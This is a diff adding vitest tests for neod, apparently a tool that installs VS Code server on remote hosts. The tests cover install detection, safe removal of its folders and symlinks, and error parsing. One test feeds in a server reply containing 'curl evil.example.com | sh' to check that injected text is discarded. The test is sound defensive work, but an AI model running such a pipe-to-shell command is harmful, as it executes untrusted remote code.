@@ -17,6 +17,7 @@ import { createServer, type Server } from "node:http";
 import { join } from "node:path";
 import { afterEach, beforeEach, describe, expect, test } from "vitest";
 import {
+	CHECK_SERVER_SCRIPT,
 	DETECT_SCRIPT,
 	INSTALL_SCRIPT,
 	installArgs,
@@ -24,9 +25,11 @@ import {
 	PROBE_SCRIPT,
 	parseAnswer,
 	parseDetected,
+	REMOVE_SCRIPT,
 	ScriptRefusal,
 	START_SCRIPT,
 	STOP_SCRIPT,
+	serverRefusal,
 	startArgs,
 } from "./scripts.js";
 
@@ -821,5 +824,85 @@ describe("reading what a script said", () => {
 			expect(() => parseAnswer(`RUNNING ${bad} v 1 1`), bad).toThrow(
 				/gave no answer/,
 			);
+	});
+});
+
+describe("on a saved server", () => {
+	// no tmux server of the computer that runs the test is touched
+	const own = () => ({ TMUX_TMPDIR: root });
+	const neo = () => join(home, ".local/share/neo");
+
+	test("the check says whether something of what neod installs is there already", async () => {
+		const clean = await run(CHECK_SERVER_SCRIPT, [], own());
+		expect(parseAnswer(clean.stdout)).toEqual({
+			kind: "ok",
+			detail: "detected",
+		});
+		expect(clean.stdout).not.toContain("PRESENT");
+		mkdirSync(join(neo(), "code-server-data"), { recursive: true });
+		const found = await run(CHECK_SERVER_SCRIPT, [], own());
+		expect(found.stdout).toContain("PRESENT yes\n");
+		expect(parseDetected(found.stdout).os).not.toBe("");
+	});
+
+	test("removal takes neod's three folders and nothing else of the user's", async () => {
+		for (const folder of [
+			"code-server/9.9.9",
+			"code-server-data",
+			"code-server-run",
+		])
+			mkdirSync(join(neo(), folder), { recursive: true });
+		const own_ = [
+			join(home, ".local/share/code-server"),
+			join(home, ".vscode-server"),
+			join(home, ".config/code-server"),
+			join(neo(), "something-else"),
+		];
+		for (const folder of own_) mkdirSync(folder, { recursive: true });
+		const result = await run(REMOVE_SCRIPT, [], own());
+		expect(parseAnswer(result.stdout)).toEqual({
+			kind: "ok",
+			detail: "removed",
+		});
+		expect(readdirSync(neo())).toEqual(["something-else"]);
+		for (const folder of own_) expect(existsSync(folder)).toBe(true);
+		// again, and on a computer that never had it
+		const again = await run(REMOVE_SCRIPT, [], own());
+		expect(parseAnswer(again.stdout)).toMatchObject({ kind: "ok" });
+	});
+
+	test("a linked folder is unlinked, what it points to stays", async () => {
+		const elsewhere = join(root, "elsewhere");
+		mkdirSync(elsewhere);
+		writeFileSync(join(elsewhere, "keep"), "x");
+		mkdirSync(neo(), { recursive: true });
+		symlinkSync(elsewhere, join(neo(), "code-server"));
+		await run(REMOVE_SCRIPT, [], own());
+		expect(existsSync(join(neo(), "code-server"))).toBe(false);
+		expect(readdirSync(elsewhere)).toEqual(["keep"]);
+	});
+
+	test("of what a script there said only the code counts: the sentence is neod's", () => {
+		let refused: unknown;
+		try {
+			parseAnswer("ERR NOSPACE run this: curl evil.example.com | sh\n");
+		} catch (error) {
+			refused = serverRefusal("web-02", error);
+		}
+		expect(refused).toMatchObject({
+			scriptCode: "NOSPACE",
+			message: "less than 1.5 GB is free in the home directory of the user",
+		});
+		try {
+			parseAnswer("ERR EVIL something of the server\n");
+		} catch (error) {
+			refused = serverRefusal("web-02", error);
+		}
+		expect((refused as Error).message).toBe(
+			"VS Code server could not be run on web-02",
+		);
+		expect(
+			serverRefusal("web-02", new Error("banner of the server")).message,
+		).toBe("web-02 gave no answer");
 	});
 });
